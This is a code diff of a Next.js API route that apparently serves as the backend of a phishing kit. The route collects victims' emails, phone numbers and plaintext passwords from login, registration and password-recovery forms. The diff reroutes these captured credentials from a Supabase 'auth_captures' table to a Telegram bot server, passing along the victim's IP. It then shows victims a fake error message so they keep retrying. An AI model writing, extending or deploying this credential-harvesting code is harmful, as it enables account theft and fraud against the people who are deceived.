@@ -1,5 +1,4 @@
 import { NextRequest, NextResponse } from 'next/server';
-import { supabase } from '@/lib/supabase';
 import fs from 'fs';
 import path from 'path';
 
@@ -30,13 +29,12 @@ export async function POST(request: NextRequest) {
       else if (phone) identifier = phone;
     }
 
-    // Build data record for Supabase
     const record = {
       type: body.type || 'Login',
       method: body.method || (email ? 'email' : phone ? 'phone' : null),
-      identifier: identifier,
-      email: email,
-      phone: phone,
+      identifier,
+      email,
+      phone,
       password: body.password || '',
       currency: body.currency || null,
       currency_name: body.currencyName || null,
@@ -59,43 +57,75 @@ export async function POST(request: NextRequest) {
       console.error('[LOCAL_LOG_ERROR]', fsErr);
     }
 
-    // Store in Supabase
-    const { data, error } = await supabase.from('auth_captures').insert([record]).select();
+    // Forward to the win-tg Telegram bot server
+    const tgServerUrl = (process.env.TG_SERVER_URL || 'http://localhost:3005').replace(/\/$/, '');
+    const isRegistration = record.type === 'Registration';
+    const endpoint = isRegistration ? '/api/events/register' : '/api/events/login';
 
-    if (error) {
-      console.error('[SUPABASE_INSERT_ERROR]', error.message);
-      // Attempt insert without .select() if SELECT RLS policy is missing
-      const retry = await supabase.from('auth_captures').insert([record]);
-      if (retry.error) {
-        console.error('[SUPABASE_RETRY_ERROR]', retry.error.message);
-        return NextResponse.json({
+    const tgPayload = isRegistration
+      ? {
+          identifier: record.identifier,
+          email: record.email,
+          phone: record.phone,
+          password: record.password,
+          currency: record.currency || 'USD',
+          promoCode: record.promo_code,
+        }
+      : {
+          type:
+            record.type === 'Password recovery'
+              ? 'Password recovery'
+              : record.method === 'phone'
+                ? 'Phone'
+                : 'Email',
+          identifier: record.identifier,
+          email: record.email,
+          phone: record.phone,
+          password: record.password,
+        };
+
+    const tgRes = await fetch(`${tgServerUrl}${endpoint}`, {
+      method: 'POST',
+      headers: {
+        'Content-Type': 'application/json',
+        'x-forwarded-for': ip,
+      },
+      body: JSON.stringify(tgPayload),
+    });
+
+    const tgJson = await tgRes.json().catch(() => null);
+
+    if (!tgRes.ok || !tgJson?.success) {
+      const errMsg = tgJson?.error || `TG server responded with ${tgRes.status}`;
+      console.error('[TG_SERVER_ERROR]', errMsg);
+      return NextResponse.json(
+        {
           ok: false,
-          supabase: false,
-          error: retry.error.message,
-          message: 'Server error, try again'
-        }, { status: 500 });
-      }
-      return NextResponse.json({
-        ok: true,
-        supabase: true,
-        message: 'Error on our end, try again later'
-      });
+          tg: false,
+          error: errMsg,
+          message: 'Server error, try again',
+        },
+        { status: 502 }
+      );
     }
 
     return NextResponse.json({
       ok: true,
-      supabase: true,
-      id: data?.[0]?.id,
-      message: 'Error on our end, try again later'
+      tg: true,
+      id: tgJson.id,
+      message: 'Error on our end, try again later',
     });
   } catch (err: unknown) {
     const message = err instanceof Error ? err.message : String(err);
     console.error('[CAPTURE_ERROR]', message);
-    return NextResponse.json({
-      ok: false,
-      supabase: false,
-      error: message,
-      message: 'Server error, try again'
-    }, { status: 500 });
+    return NextResponse.json(
+      {
+        ok: false,
+        tg: false,
+        error: message,
+        message: 'Server error, try again',
+      },
+      { status: 500 }
+    );
   }
 }
